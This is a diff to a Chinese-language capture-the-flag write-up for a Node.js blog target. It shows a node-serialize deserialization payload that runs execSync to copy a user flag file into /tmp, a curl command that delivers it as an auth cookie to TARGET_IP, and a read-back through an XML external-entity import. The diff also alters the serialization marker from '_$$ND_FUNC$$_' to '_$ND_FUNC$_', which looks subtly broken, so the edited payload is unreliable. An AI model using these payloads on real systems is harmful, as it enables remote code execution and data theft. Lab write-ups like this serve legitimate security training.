@@ -130,17 +130,25 @@ payload = {
 print(urllib.parse.quote(json.dumps(payload, separators=(",", ":")), safe=""))
 ~~~
 
-将输出作为 auth Cookie 发送到首页。随后使用第二阶段的 XML 文件读取方式读取 /tmp/nodeblog-rce-proof，确认命令以 nodeblog Web 进程身份执行。
+将输出保存为 COOKIE，并发送到首页：
+
+~~~bash
+COOKIE='<URL_ENCODED_JSON>'
+curl -sS --cookie "auth=$COOKIE" http://TARGET_IP:5000/
+~~~
+
+这个 Cookie 用于触发反序列化副作用，不一定会通过后续签名验证，也不应把它当作已经建立的作者会话。读取临时文件时，继续使用第一阶段保存的有效作者会话 cookies.txt，通过文章导入功能读取 /tmp/nodeblog-rce-proof，确认命令以 nodeblog Web 进程身份执行。
 
 确认执行上下文后，将命令改为读取 Web 账户的 Flag 文件并写入临时文件：
 
 ~~~python
 payload = {
-    "rce": "_$$ND_FUNC$$_function(){require('child_process').execSync('cat /home/nodeblog/user.txt > /tmp/nodeblog-flag03-proof');}()"
+    "rce": "_$ND_FUNC$_function(){require('child_process').execSync('cat /home/nodeblog/user.txt > /tmp/nodeblog-flag03-proof');}()"
 }
+print(urllib.parse.quote(json.dumps(payload, separators=(",", ":")), safe=""))
 ~~~
 
-再次发送构造后的 auth Cookie，并通过文章导入中的外部实体读取 /tmp/nodeblog-flag03-proof。读取到的内容即为第三枚 Flag。
+把新生成的 Cookie 值发送到首页触发命令执行。随后仍使用第一阶段保存的有效作者会话，通过文章导入中的外部实体读取 /tmp/nodeblog-flag03-proof。读取到的内容即为第三枚 Flag。
 
 ### 原理与漏洞根因
 
